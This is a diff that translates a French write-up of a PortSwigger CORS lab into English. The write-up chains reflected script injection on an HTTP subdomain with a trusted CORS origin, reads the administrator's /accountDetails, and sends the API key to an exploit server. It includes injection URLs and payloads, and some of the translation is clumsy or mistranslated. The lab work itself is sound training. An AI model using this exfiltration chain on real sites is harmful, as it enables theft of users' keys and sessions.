@@ -1,22 +1,41 @@
 ---
+description: >-
+  CORS with Insecure Confidence Protocols notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: shuffle
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# CORS with Insecure Confidence Protocols
 
-# CORS avec protocoles non sécurisés de confiance
-
-### CORS vulnerability with trusted insecure protocols
+### CORS Vulnerability with Trusted Insecure Protocols
 
 {% embed url="https://portswigger.net/web-security/cors/lab-breaking-https-attack" %}
 
-Le site a une configuration CORS vulnérable : il fait confiance à tous les **sous-domaines**, même lorsqu’ils utilisent **HTTP**. L’objectif est de récupérer la clé API de l’administrateur via CORS et de l’exfiltrer vers le serveur d’exploit.
+The site has a vulnerable CORS configuration: it trusts all **subdomains**, even when using **HTTP**. The goal is to retrieve the administrator's API key via CORS and to extract it to the operating server.
 
-Identifiants fournis : `wiener:peter`.Le site a une configuration CORS vulnérable : il fait confiance à tous les **sous-domaines**, même lorsqu’ils utilisent **HTTP**. L’objectif est de récupérer la clé API de l’administrateur via CORS et de l’exfiltrer vers le serveur d’exploit.
+Provided credentials: `wiener:peter`.The site has a vulnerable CORS configuration: it trusts all **subdomains**, even when using **HTTP**. The goal is to retrieve the administrator's API key via CORS and to extract it to the operating server.
 
-Identifiants fournis : `wiener:peter`.
+Provided credentials: `wiener:peter`.
 
 #### Constatations
 
-* Le domaine racine est accepté en **HTTP** :
+* The root domain is accepted in **HTTP**:
 
 {% code overflow="wrap" %}
 ```html
@@ -26,7 +45,7 @@ Origin: http://0a550036047e216980caa86b00fb0073.web-security-academy.net
 
 <figure><img src="../../.gitbook/assets/{753528B9-5C90-4408-9586-F6637353734E}.png" alt=""><figcaption></figcaption></figure>
 
-Les **sous-domaines** en HTTP sont également acceptés :
+**Subdomains** in HTTP are also accepted:
 
 {% code overflow="wrap" %}
 ```
@@ -36,7 +55,7 @@ Origin: http://jord4n.0a550036047e216980caa86b00fb0073.web-security-academy.net
 
 <figure><img src="../../.gitbook/assets/{57F2E23A-5484-40D4-8C5A-8906831F81CD}.png" alt=""><figcaption></figcaption></figure>
 
-Sous-domaine repéré via “check stock” :
+Sub-domain identified via stockcheck:
 
 {% code overflow="wrap" %}
 ```html
@@ -46,7 +65,7 @@ https://stock.0a550036047e216980caa86b00fb0073.web-security-academy.net/?product
 
 <figure><img src="../../.gitbook/assets/{80D49520-3E5E-495C-A92D-68219230C80D}.png" alt=""><figcaption></figcaption></figure>
 
-Ce point reflète `productId` → **injection HTML/JS** possible :
+This item reflects `productId` → ** HTML/JS** injection possible:
 
 ```html
 ?productId=test&storeId=1
@@ -63,9 +82,9 @@ Ce point reflète `productId` → **injection HTML/JS** possible :
 
 <figure><img src="../../.gitbook/assets/{09CEDAD3-B9FB-430C-AEC1-5E4B705090F5}.png" alt=""><figcaption></figcaption></figure>
 
-#### Exploitation (lecture de /accountDetails et exfiltration)
+#### Exploitation (lecture De /accountDetails Et Exfiltration)
 
-Script XHR utilisé (envoyé via le sous-domaine) :
+XHR Script used (sent via subdomain):
 
 ```javascript
 <script>
@@ -79,7 +98,7 @@ Script XHR utilisé (envoyé via le sous-domaine) :
 </script>
 ```
 
-Injection du script dans le paramètre `productId` du sous-domaine vulnérable :
+Inject script into the `productId` parameter of the vulnerable subdomain:
 
 ```javascript
 https://stock.0a550036047e216980caa86b00fb0073.web-security-academy.net/?productId=<script>
@@ -93,11 +112,11 @@ https://stock.0a550036047e216980caa86b00fb0073.web-security-academy.net/?product
 </script>&storeId=1
 ```
 
-Redirection vers l’URL d’exploit avec la variable `apiKey` contenant la réponse encodée.
+Redirect to the URL to exploit with the `apiKey` variable containing the encoded response.
 
 <figure><img src="../../.gitbook/assets/{1831EA33-51C0-474F-81CA-62F01D01AA52}.png" alt=""><figcaption></figcaption></figure>
 
-#### Charge utile envoyée à la victime (version URL-encodée)
+#### Payload Sent to Victim (URL-encoded Version)
 
 ```javascript
 <script>
@@ -105,11 +124,11 @@ document.location = 'http://stock.0a550036047e216980caa86b00fb0073.web-security-
 </script>
 ```
 
-* Réception de l’API key sur le serveur d’exploit via le paramètre `apiKey`.
+* Receiving API key on the server to exploit via the `apiKey` parameter.
 
 <figure><img src="../../.gitbook/assets/{8A3DE62E-6543-4074-BCEB-34162FD66695}.png" alt=""><figcaption></figcaption></figure>
 
-* Décodage effectué avec :
+* Decoding performed with:
 
 ```bash
 echo -n "ewogICJ1c2VybmFtZSI6ICJhZG1pbmlzdHJhdG9yIiwKICAiZW1haWwiOiAiIiwKICAiYXBpa2V5IjogIllUY0ViOFFLb3F1SE90MTJ4bGt1M1ZoYTlFNk0wbDJIIiwKICAic2Vzc2lvbnMiOiBbCiAgICAiZ25yTGM2UDVEb01uQmxyUTczQ3l6SldBUnJzTXJpYlciCiAgXQp9" | base64 -d
